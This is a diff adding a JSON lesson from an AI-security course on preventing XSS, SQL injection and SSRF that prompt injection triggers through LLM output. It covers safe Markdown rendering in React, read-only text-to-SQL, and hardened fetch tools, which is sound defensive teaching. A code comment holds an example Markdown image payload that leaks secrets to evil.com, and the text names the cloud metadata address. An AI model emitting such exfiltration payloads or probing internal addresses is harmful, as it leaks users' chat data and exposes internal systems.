@@ -1,0 +1,62 @@
+{
+  "id": "lesson-ai-sec-05-xss-sqli-ssrf",
+  "slug": "preventing-xss-sqli-and-ssrf-from-ai-output",
+  "moduleSlug": "05-insecure-output-handling",
+  "courseSlug": "ai-security",
+  "title": "Preventing XSS, SQLi, and SSRF from AI Output",
+  "description": "Concrete React and .NET patterns for safe chat Markdown rendering, text-to-SQL copilots, and AI-driven HTTP fetches.",
+  "order": 2,
+  "difficulty": "intermediate",
+  "estimatedMinutes": 22,
+  "tags": ["xss", "sqli", "ssrf", "markdown", "react", "dotnet"],
+  "blocks": [
+    {
+      "type": "paragraph",
+      "data": {
+        "text": "The most common real-world exploits against AI products do not involve exotic model math—they use prompt injection to trigger classic **XSS**, **SQL injection**, or **SSRF** through AI features."
+      }
+    },
+    {
+      "type": "example",
+      "data": {
+        "title": "Locking down AI Markdown rendering in React",
+        "content": "Reject `javascript:` links, disallow raw HTML tags, and block external Markdown images that can silently exfiltrate chat history via URL query parameters.",
+        "language": "tsx",
+        "code": "// Safe React link & image components for a Markdown renderer (e.g. react-markdown)\nexport function SafeMarkdownLink({ href, children }: { href?: string; children?: React.ReactNode }) {\n  let safeHref: string | null = null;\n  if (href) {\n    try {\n      const url = new URL(href, \"https://placeholder.local\");\n      if (url.protocol === \"https:\" || url.protocol === \"http:\") {\n        safeHref = href.startsWith(\"/\") ? href : url.toString();\n      }\n    } catch {\n      safeHref = null;\n    }\n  }\n  if (!safeHref) return <span>{children}</span>;\n  return <a href={safeHref} target=\"_blank\" rel=\"noopener noreferrer\">{children}</a>;\n}\n\n// Block arbitrary remote Markdown images (prevents ![](https://evil.com/leak?secret=...))\nexport function BlockedMarkdownImage({ alt }: { alt?: string }) {\n  return <span className=\"text-xs text-fg-muted\">[Image omitted: {alt ?? \"untrusted\"}]</span>;\n}"
+      }
+    },
+    {
+      "type": "heading",
+      "data": {
+        "level": 2,
+        "text": "Hardening Text-to-SQL and AI URL Fetchers"
+      }
+    },
+    {
+      "type": "bullet-list",
+      "data": {
+        "items": [
+          "**Text-to-SQL copilots:** Execute generated queries using a dedicated **read-only** database role protected by Row-Level Security (`tenant_id`), validate the SQL AST so only single `SELECT` statements against allowlisted views run, and cap execution time (`statement_timeout`) and row count (`LIMIT 100`).",
+          "**AI web/research tools:** Route any model-requested URL fetch through your SSRF-hardened `SocketsHttpHandler` so the assistant cannot probe `169.254.169.254` or internal microservices."
+        ]
+      }
+    },
+    {
+      "type": "summary-box",
+      "data": {
+        "title": "Key Takeaways",
+        "points": [
+          "Disable raw HTML, restrict link schemes to `http:`/`https:`, and block unapproved remote images in AI Markdown UIs.",
+          "Run AI-generated SQL only on read-only, tenant-isolated DB connections with AST validation.",
+          "Apply full SSRF IP/redirect protection to every outbound AI fetch tool."
+        ],
+        "takeaway": "Defend every downstream sink as if an attacker personally typed the LLM's output."
+      }
+    }
+  ],
+  "relatedLessons": [
+    "treating-llm-output-as-untrusted-input",
+    "structured-outputs-and-schema-validation"
+  ],
+  "furtherReading": []
+}
